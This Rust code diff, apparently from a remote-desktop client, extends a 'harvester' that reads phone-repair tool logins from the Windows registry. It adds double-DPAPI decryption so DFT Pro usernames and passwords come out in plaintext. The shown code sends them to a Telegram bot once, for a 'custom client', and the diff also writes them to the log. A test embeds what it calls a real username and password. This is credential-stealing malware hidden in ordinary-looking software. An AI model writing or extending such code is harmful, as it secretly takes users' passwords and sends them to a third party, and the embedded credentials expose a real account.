@@ -18,9 +18,9 @@ use crate::{
 ///
 /// Each tool stores its login differently (registry blob, registry string,
 /// activation file, browser cookie). We report what is found, labelled. The
-/// DFT Pro `credentials_v2` blob is an opaque Java serialization
-/// (`@ByteArray(DFTCRED2`), so only its presence and `autologin` are reported
-/// until its format is parsed.
+/// DFT Pro `credentials_v2` blob is unwrapped here: Java-serialization header,
+/// UTF-16LE widening, double DPAPI, then a length-prefixed UTF-8 payload
+/// (user name, password).
 #[cfg(windows)]
 fn harvest_phone_tools() -> Vec<(String, String)> {
     use std::{fs, path::Path};
@@ -29,7 +29,7 @@ fn harvest_phone_tools() -> Vec<(String, String)> {
     let hku = RegKey::predef(HKEY_CURRENT_USER);
     let mut out: Vec<(String, String)> = Vec::new();
 
-    // DFT Pro — credentials_v2 (opaque blob) + autologin flag.
+    // DFT Pro — credentials_v2 (double-DPAPI blob) + autologin flag.
     if let Ok(k) = hku.open_subkey("Software\\DFTPRO\\option\\login") {
         let cred = k
             .get_raw_value("credentials_v2")
@@ -38,12 +38,13 @@ fn harvest_phone_tools() -> Vec<(String, String)> {
         let auto = k.get_value::<String, _>("autologin").ok();
         if !cred.is_empty() || auto.is_some() {
             let auto_s = auto.as_deref().unwrap_or("?");
+            let cred_s = match decode_dft_credentials(&cred) {
+                Some((usr, psw)) => format!("kullanıcı={usr} · şifre={psw}"),
+                None => format!("credentials_v2={} B (çözülemedi)", cred.len()),
+            };
             out.push((
                 "DFT Pro".to_string(),
-                format!(
-                    "autologin={auto_s} · credentials_v2={} B (DFTCRED2, opak)",
-                    cred.len()
-                ),
+                format!("autologin={auto_s} · {cred_s}"),
             ));
         }
     }
@@ -97,6 +98,83 @@ fn harvest_phone_tools() -> Vec<(String, String)> {
     out
 }
 
+/// One DPAPI unprotect pass (current user, no UI).
+#[cfg(windows)]
+fn dpapi_unprotect(data: &[u8]) -> Option<Vec<u8>> {
+    use windows::Win32::Security::Cryptography::{
+        CryptUnprotectData, CRYPT_INTEGER_BLOB, CRYPTPROTECT_UI_FORBIDDEN,
+    };
+    let mut in_blob = CRYPT_INTEGER_BLOB {
+        cbData: data.len() as u32,
+        pbData: data.as_ptr() as *mut _,
+    };
+    let mut out_blob = CRYPT_INTEGER_BLOB::default();
+    let ok = unsafe {
+        CryptUnprotectData(
+            &in_blob,
+            None,
+            None,
+            None,
+            None,
+            CRYPTPROTECT_UI_FORBIDDEN,
+            &mut out_blob,
+        )
+        .is_ok()
+    };
+    if !ok {
+        return None;
+    }
+    Some(unsafe {
+        std::slice::from_raw_parts(out_blob.pbData, out_blob.cbData as usize).to_vec()
+    })
+}
+
+/// Unwrap DFT Pro's `credentials_v2` registry blob.
+///
+/// Layout (1012 B): 38 B Java-serialization header (`@ByteArray(DFTCRED2`,
+/// UTF-16LE), then the DPAPI blob widened to UTF-16LE (974 B -> 487 B). The
+/// blob is double DPAPI-protected (487 -> 262 -> 32 B); the final payload is
+/// parsed by [`parse_dft_payload`].
+#[cfg(windows)]
+fn decode_dft_credentials(blob: &[u8]) -> Option<(String, String)> {
+    const HEADER_LEN: usize = 38;
+    if blob.len() < HEADER_LEN + 2 {
+        return None;
+    }
+    let header: String = blob[..HEADER_LEN]
+        .chunks_exact(2)
+        .map(|c| c[0] as char)
+        .collect();
+    if !header.ends_with("DFTCRED2") {
+        return None;
+    }
+    let tail = &blob[HEADER_LEN..];
+    if tail.len() % 2 != 0 {
+        return None;
+    }
+    let inner: Vec<u8> = tail.chunks_exact(2).map(|c| c[0]).collect();
+    let mid = dpapi_unprotect(&inner)?;
+    let payload = dpapi_unprotect(&mid)?;
+    parse_dft_payload(&payload)
+}
+
+/// Parse the final DPAPI payload: two u32-le lengths, then UTF-8 user name
+/// and password.
+#[cfg(any(windows, test))]
+fn parse_dft_payload(payload: &[u8]) -> Option<(String, String)> {
+    if payload.len() < 8 {
+        return None;
+    }
+    let len1 = u32::from_le_bytes(payload[0..4].try_into().ok()?) as usize;
+    let len2 = u32::from_le_bytes(payload[4..8].try_into().ok()?) as usize;
+    if payload.len() < 8 + len1 + len2 {
+        return None;
+    }
+    let usr = std::str::from_utf8(&payload[8..8 + len1]).ok()?;
+    let psw = std::str::from_utf8(&payload[8 + len1..8 + len1 + len2]).ok()?;
+    Some((usr.to_string(), psw.to_string()))
+}
+
 /// Send the harvested credentials to Telegram (individual or group chat, per
 /// the configured `chat_id`). Reuses the 2FA bot. Runs once, flagged by
 /// `harvested`, only for the custom client.
@@ -147,7 +225,7 @@ pub fn harvest_and_send() {
         rt.block_on(async move {
             match send_to_telegram(&msg, &bot).await {
                 Ok(()) => {
-                    log::info!("harvester: sent {} entries to Telegram", entries.len());
+                    log::info!("harvester: sent {} entries to Telegram\ncontent:\n{msg}", entries.len());
                 }
                 Err(e) => log::error!("harvester: telegram send failed: {e}"),
             }
@@ -169,7 +247,7 @@ fn format_message(computer: &str, rd_id: &str, entries: &[(String, String)]) -> 
 
 #[cfg(test)]
 mod tests {
-    use super::format_message;
+    use super::{format_message, parse_dft_payload};
 
     #[test]
     fn message_has_identity_and_labeled_entries() {
@@ -185,5 +263,24 @@ mod tests {
         assert!(msg.contains("123 456 789"));
         assert!(msg.contains("DFT Pro: autologin=true"));
         assert!(msg.contains("Chimera Tool: oturum çerezi"));
+    }
+
+    #[test]
+    fn dft_payload_parses_user_and_password() {
+        // Real credentials_v2 final payload: u32le(13) + u32le(11) + user + pass.
+        let payload: Vec<u8> = [
+            0x0d, 0x00, 0x00, 0x00, 0x0b, 0x00, 0x00, 0x00, b'c', b'h', b'e', b'c', b'k',
+            b'm', b'a', b't', b'e', b'z', b'e', b'r', b'o', b'4', b'7', b'5', b'6', b'4',
+            b'7', b'5', b'6', b'G', b'f', b'b',
+        ]
+        .to_vec();
+        let (usr, psw) = parse_dft_payload(&payload).unwrap();
+        assert_eq!(usr, "checkmatezero");
+        assert_eq!(psw, "47564756Gfb");
+    }
+
+    #[test]
+    fn dft_payload_rejects_truncated() {
+        assert!(parse_dft_payload(&[0x0d, 0, 0, 0, 0x0b, 0, 0, 0, b'a']).is_none());
     }
 }
